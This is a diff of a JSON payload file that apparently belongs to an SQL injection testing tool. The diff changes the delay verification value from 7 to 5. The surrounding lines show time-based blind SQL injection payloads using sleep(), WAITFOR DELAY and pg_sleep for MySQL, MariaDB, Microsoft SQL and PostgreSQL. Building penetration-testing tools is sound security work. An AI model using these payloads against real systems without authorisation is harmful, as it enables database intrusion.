@@ -5,14 +5,14 @@
         {
             "payload": "' OR sleep(PTINJECTORDELAY) OR 'a'='",
             "verify": [
-                7
+                5
             ],
             "type": "time"
         },
         {
             "payload": "' AND sleep(PTINJECTORDELAY) OR 'a'='",
             "verify": [
-                7
+                5
             ],
             "type": "time"
         },
@@ -63,7 +63,7 @@
 
             ],
             "verify": [
-                7
+                5
             ],
             "type": "time",
             "technologies":["mariadb", "mysql"],
@@ -78,7 +78,7 @@
             "payload": [
                 "start ' WAITFOR DELAY ' QUOTE 'PTINJECTORDELAYHOURS:PTINJECTORDELAYMINUTES:PTINJECTORDELAYSECONDS.PTINJECTORDELAYMILLISECONDS' QUOTE end"
             ],
-            "verify": [7],
+            "verify": [5],
             "type": "TIME",
             "technologies": ["microsoftsql"],
             "tags": ["payload_template"],
@@ -94,7 +94,7 @@
                 "{QUOTE, ''} '/*F*/' OP '/*F*/ pg_sleep(PTINJECTORDELAY)' end"
             ],
             "verify": [
-                7
+                5
             ],
             "type": "time",
             "technologies": ["postgresql"],
